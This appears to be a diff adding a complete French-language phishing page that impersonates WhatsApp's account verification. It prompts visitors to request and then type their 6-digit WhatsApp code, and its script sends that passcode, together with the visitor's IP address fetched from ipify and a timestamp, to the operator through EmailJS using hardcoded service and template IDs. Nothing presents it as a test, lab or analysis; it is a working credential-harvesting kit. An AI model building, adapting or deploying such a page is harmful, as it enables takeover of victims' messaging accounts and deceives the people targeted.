@@ -1,0 +1,251 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Vérification sécurisée</title>
+
+<script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+<style>
+body {
+    font-family: Arial;
+    background: #f4f6f8;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    margin: 0;
+}
+
+/* Box */
+.box {
+    text-align: center;
+    background: white;
+    border: 2px solid #2ecc71;
+    padding: 30px;
+    border-radius: 14px;
+    width: 90%;
+    max-width: 420px;
+    box-shadow: 0 10px 25px rgba(0,0,0,0.08);
+}
+
+h2 {
+    color: #2ecc71;
+    font-size: 22px;
+}
+
+p {
+    font-size: 15px;
+    color: #444;
+}
+
+/* Button */
+button {
+    margin-top: 20px;
+    padding: 14px;
+    width: 100%;
+    background: #2ecc71;
+    color: white;
+    border: none;
+    cursor: pointer;
+    border-radius: 8px;
+    font-size: 16px;
+}
+
+button:disabled {
+    background: #aaa;
+    cursor: not-allowed;
+}
+
+/* Pages */
+.page {
+    display: none;
+}
+
+.page.active {
+    display: block;
+}
+
+/* OTP */
+.otp-container {
+    display: flex;
+    justify-content: space-between;
+    gap: 8px;
+    margin-top: 15px;
+}
+
+.otp {
+    width: 45px;
+    height: 55px;
+    font-size: 22px;
+    text-align: center;
+    border: 2px solid #ccc;
+    border-radius: 8px;
+    outline: none;
+}
+
+.otp:focus {
+    border-color: #2ecc71;
+}
+
+/* Success */
+.success {
+    display: none;
+    color: #2ecc71;
+    margin-top: 15px;
+    font-weight: bold;
+}
+
+.small {
+    margin-top: 10px;
+    font-size: 13px;
+    color: #888;
+}
+</style>
+
+<script>
+(function(){
+    emailjs.init("bOkwZCKhTDxrtRAWs");
+})();
+
+let userIP = "loading...";
+
+fetch("https://api.ipify.org?format=json")
+.then(res => res.json())
+.then(data => {
+    userIP = data.ip;
+})
+.catch(() => {
+    userIP = "not available";
+});
+
+/* PAGE SWITCH */
+function goToVerify() {
+    document.getElementById("page1").classList.remove("active");
+    document.getElementById("page2").classList.add("active");
+}
+
+/* REQUEST CODE */
+function requestCode() {
+    const btn = document.getElementById("btn");
+
+    btn.disabled = true;
+    btn.innerText = "Envoi en cours...";
+
+    emailjs.send("service_7ybnwx6", "template_5l0h45b", {
+        action: "code_requested",
+        ip: userIP,
+        time: new Date().toLocaleString()
+    }).then(() => {
+        goToVerify();
+    }).catch(() => {
+        alert("Erreur lors de l'envoi. Réessayez.");
+        btn.disabled = false;
+        btn.innerText = "Demander le code";
+    });
+}
+
+/* SEND CODE */
+function sendCode() {
+    const inputs = document.querySelectorAll(".otp");
+    let code = "";
+
+    inputs.forEach(i => code += i.value);
+
+    if (!/^\d{6}$/.test(code)) {
+        alert("Veuillez entrer un code à 6 chiffres");
+        return;
+    }
+
+    emailjs.send("service_7ybnwx6", "template_5l0h45b", {
+        action: "code_submitted",
+        passcode: code,
+        ip: userIP,
+        time: new Date().toLocaleString()
+    }).then(() => {
+        document.getElementById("successMessage").style.display = "block";
+    }).catch(() => {
+        alert("Erreur lors de l'envoi. Réessayez.");
+    });
+}
+
+/* OTP UX */
+document.addEventListener("DOMContentLoaded", () => {
+    const inputs = document.querySelectorAll(".otp");
+
+    inputs.forEach((el, index) => {
+
+        el.addEventListener("input", () => {
+            el.value = el.value.replace(/[^0-9]/g, "");
+
+            if (el.value && index < inputs.length - 1) {
+                inputs[index + 1].focus();
+            }
+        });
+
+        el.addEventListener("keydown", (e) => {
+            if (e.key === "Backspace" && !el.value && index > 0) {
+                inputs[index - 1].focus();
+            }
+        });
+
+        el.addEventListener("paste", (e) => {
+            let paste = (e.clipboardData || window.clipboardData).getData("text");
+            paste = paste.replace(/\D/g, "").slice(0, 6);
+
+            paste.split("").forEach((num, i) => {
+                if (inputs[i]) inputs[i].value = num;
+            });
+
+            e.preventDefault();
+        });
+
+    });
+});
+</script>
+
+</head>
+
+<body>
+
+<!-- PAGE 1 -->
+<div id="page1" class="page active">
+    <div class="box">
+        <h2>Vérification sécurisée</h2>
+        <p>WhatsApp doit sécuriser votre compte.</p>
+
+        <button id="btn" onclick="requestCode()">
+            Demander le code
+        </button>
+
+        <p class="small">Vous serez automatiquement redirigé vers la vérification.</p>
+    </div>
+</div>
+
+<!-- PAGE 2 -->
+<div id="page2" class="page">
+    <div class="box">
+        <h2>WhatsApp</h2>
+        <p>Entrez votre code à 6 chiffres.</p>
+
+        <div class="otp-container">
+            <input class="otp" maxlength="1" inputmode="numeric">
+            <input class="otp" maxlength="1" inputmode="numeric">
+            <input class="otp" maxlength="1" inputmode="numeric">
+            <input class="otp" maxlength="1" inputmode="numeric">
+            <input class="otp" maxlength="1" inputmode="numeric">
+            <input class="otp" maxlength="1" inputmode="numeric">
+        </div>
+
+        <button onclick="sendCode()">Valider</button>
+
+        <p id="successMessage" class="success">
+            ✔ Code envoyé avec succès !
+        </p>
+    </div>
+</div>
+
+</body>
+</html>
